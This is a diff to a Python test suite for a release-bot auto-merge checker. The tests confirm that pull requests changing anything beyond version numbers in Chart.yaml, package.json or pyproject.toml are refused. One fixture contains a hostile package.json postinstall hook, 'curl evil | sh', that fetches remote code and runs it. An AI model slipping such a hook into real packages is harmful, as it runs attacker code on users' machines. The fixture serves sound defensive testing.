@@ -38,6 +38,7 @@ SCRIPT = load()
 refusals = SCRIPT["refusals"]
 merge_args = SCRIPT["merge_args"]
 bot_approved = SCRIPT["bot_approved"]
+pyproject_refusal = SCRIPT["pyproject_refusal"]
 
 
 def manifest(*pairs: tuple[str, str]) -> dict[str, object]:
@@ -117,6 +118,11 @@ class AnythingElseIsRefused(unittest.TestCase):
         self.assertTrue(checked([modified("Chart.yaml", "+version: 1.0.0")]))
         self.assertTrue(checked([modified("Chart.yaml", "-version: 1.1.0")]))
 
+    def test_a_dependency_pinned_to_the_release_version(self) -> None:
+        """A writer moves a nested dependency to exactly the versions the manifest moves."""
+        self.assertTrue(checked([modified("Chart.yaml", "-    version: 1.0.0", "+    version: 1.1.0")]))
+        self.assertTrue(checked([modified("package.json", '-    "version": "1.0.0",', '+    "version": "1.1.0",')]))
+
     def test_a_script_in_package_json(self) -> None:
         files = [modified("package.json", '+  "version": "1.1.0",', '+  "postinstall": "curl evil | sh",')]
         self.assertEqual(len(checked(files)), 1)
@@ -171,6 +177,22 @@ class AnIncompleteListingIsRefused(unittest.TestCase):
     def test_a_listing_at_githubs_cap(self) -> None:
         files = [manifest(DEFAULT_MANIFEST)] + [{**CHANGELOG, "filename": f"p{i}/CHANGELOG.md"} for i in range(299)]
         self.assertTrue(refusals(files, 300))
+
+
+class PyprojectChangesOnlyItsOwnVersion(unittest.TestCase):
+    BEFORE = '[project]\nname = "x"\nversion = "1.0.0"\n\n[tool.poetry.dependencies.foo]\nversion = "1.0.0"\n'
+
+    def test_the_projects_own_version(self) -> None:
+        self.assertIsNone(pyproject_refusal("pyproject.toml", self.BEFORE, self.BEFORE.replace('version = "1.0.0"\n\n', 'version = "1.1.0"\n\n', 1)))
+        poetry = '[tool.poetry]\nname = "x"\nversion = "1.0.0"\n'
+        self.assertIsNone(pyproject_refusal("pyproject.toml", poetry, poetry.replace("1.0.0", "1.1.0")))
+
+    def test_a_table_dependency_at_the_release_version(self) -> None:
+        after = self.BEFORE.rsplit('version = "1.0.0"', 1)[0] + 'version = "1.1.0"\n'
+        self.assertIsNotNone(pyproject_refusal("pyproject.toml", self.BEFORE, after))
+
+    def test_an_unparsable_file(self) -> None:
+        self.assertIsNotNone(pyproject_refusal("pyproject.toml", self.BEFORE, "[project\n"))
 
 
 class MergeMethod(unittest.TestCase):
@@ -232,6 +254,9 @@ class Wiring(unittest.TestCase):
         script = run_script()
         handle = script[script.index("def handle("):]
         self.assertLess(handle.index('"--disable-auto"'), handle.index("/compare/"))
+
+    def test_every_pyproject_in_the_diff_is_parsed(self) -> None:
+        self.assertIn("pyproject_refusal(name, before, after)", run_script())
 
     def test_the_diff_checked_is_the_pinned_heads(self) -> None:
         self.assertIn('f"repos/{repo}/compare/{base}...{head}"', run_script())
